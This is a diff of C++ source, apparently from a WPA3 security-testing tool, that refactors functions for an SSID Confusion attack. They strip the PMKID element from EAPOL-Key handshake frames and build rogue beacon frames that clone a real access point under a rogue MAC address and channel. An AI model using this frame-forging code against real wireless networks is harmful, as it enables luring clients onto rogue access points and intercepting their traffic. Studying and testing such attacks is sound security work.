@@ -7,10 +7,8 @@
 #include "net_parser/eap_defs.h"
 #include "net_parser/kde_defs.h"
 #include <cstring>
-
 namespace wpa3_tester::ssid_confusion {
 using namespace std;
-
 bool strip_pmkid_kde(frame_raw_t &raw) {
 	using namespace eap;
 	using namespace kde;
@@ -21,12 +19,12 @@ bool strip_pmkid_kde(frame_raw_t &raw) {
 	if(raw.size() < eapol_off + sizeof(EapolKeyFixed)) return false;
 	if(raw[eapol_off + EAPOL_TYPE_OFF] != EAPOL_KEY) return false;
 	const size_t kdlen_off = eapol_off + EAPOL_KEY_OFF_KD_LEN;
-	const uint16_t kdlen = byte_order::load_be<uint16_t>(raw, kdlen_off);
+	const auto kdlen = byte_order::load_be<uint16_t>(raw, kdlen_off);
 	if(kdlen < PMKID_KDE_SIZE || raw.size() < eapol_off + EAPOL_KEY_OFF_KD + kdlen) return false;
 	const size_t pktlen_off = eapol_off + EAPOL_LEN_OFF;
-	const uint16_t pktlen = byte_order::load_be<uint16_t>(raw, pktlen_off);
+	const auto pktlen = byte_order::load_be<uint16_t>(raw, pktlen_off);
 	if(pktlen < PMKID_KDE_SIZE) return false;
-	const auto pmkid_kde = make_pmkid_kde();
+	constexpr auto pmkid_kde = make_pmkid_kde();
 	const auto kd_begin = raw.begin() + static_cast<ptrdiff_t>(eapol_off + EAPOL_KEY_OFF_KD);
 	const auto kd_end   = kd_begin + kdlen;
 	const auto kde_it   = std::search(kd_begin, kd_end, pmkid_kde.begin(), pmkid_kde.begin() + KDE_HDR_SIZE);
@@ -36,30 +34,26 @@ bool strip_pmkid_kde(frame_raw_t &raw) {
 	byte_order::store_be<uint16_t>(raw, pktlen_off, static_cast<uint16_t>(pktlen - PMKID_KDE_SIZE));
 	return true;
 }
-
 frame_raw_t SsidConfusion::make_confused_beacon(const frame_raw_t &real,
 	const MacAddr &rogue_mac, const Channel &rogue_ch,
 	const optional<string> &confused_ssid) {
 	if(real.size() < sizeof(dot11::MgmtHdr) + sizeof(dot11::BeaconFixed)) return {};
 	const auto *real_hdr = reinterpret_cast<const dot11::MgmtHdr *>(real.data());
-	const size_t fixed_off = sizeof(dot11::MgmtHdr);
-	const size_t ie_start = fixed_off + sizeof(dot11::BeaconFixed);
+	constexpr size_t fixed_off = sizeof(dot11::MgmtHdr);
+	constexpr size_t ie_start = fixed_off + sizeof(dot11::BeaconFixed);
 	const uint8_t *ies = real.data() + ie_start;
 	const size_t ies_len = real.size() - ie_start;
-
 	dot11::MgmtHdr hdr{};
 	hdr.fc = {dot11::make_fc0(dot11::TYPE_MGMT, dot11::MGMT_BEACON), 0};
 	hdr.addr1 = real_hdr->addr1;
 	hdr.addr2 = rogue_mac;
 	hdr.addr3 = rogue_mac;
-
 	frame_raw_t out;
 	out.reserve(real.size());
 	out.resize(sizeof(hdr) + sizeof(dot11::BeaconFixed));
 	memcpy(out.data(), &hdr, sizeof(hdr));
 	memcpy(out.data() + fixed_off, real.data() + fixed_off, sizeof(dot11::BeaconFixed));
-
-	const bool is_24ghz = (rogue_ch.band == WifiBand::BAND_2_4);
+	const bool is_24ghz = rogue_ch.band == WifiBand::BAND_2_4;
 	for(size_t i = 0; i + dot11::IE_HDR_SIZE <= ies_len;) {
 		const uint8_t tag = ies[i];
 		const uint8_t len = ies[i + 1];
@@ -77,9 +71,8 @@ frame_raw_t SsidConfusion::make_confused_beacon(const frame_raw_t &real,
 			// VHT IEs are invalid on 2.4 GHz
 		} else {
 			out.insert(out.end(), ies + i, ies + i + dot11::IE_HDR_SIZE + len);
-			if(tag == static_cast<uint8_t>(dot11::IE_DS_PARAM_SET) && len >= 1) {
-				out[pos + dot11::IE_HDR_SIZE] = rogue_ch.ch_num;
-			} else if(tag == static_cast<uint8_t>(dot11::IE_HT_OPERATION) && len >= 1) {
+			if((tag == static_cast<uint8_t>(dot11::IE_DS_PARAM_SET) ||
+				tag == static_cast<uint8_t>(dot11::IE_HT_OPERATION))&& len >= 1) {
 				out[pos + dot11::IE_HDR_SIZE] = rogue_ch.ch_num;
 			} else if(tag == static_cast<uint8_t>(dot11::IE_TIM) && len >= 4) {
 				// TIM bitmap 0xFF: signals pending traffic for all STAs -> keeping clients awake (on PS-Poll)
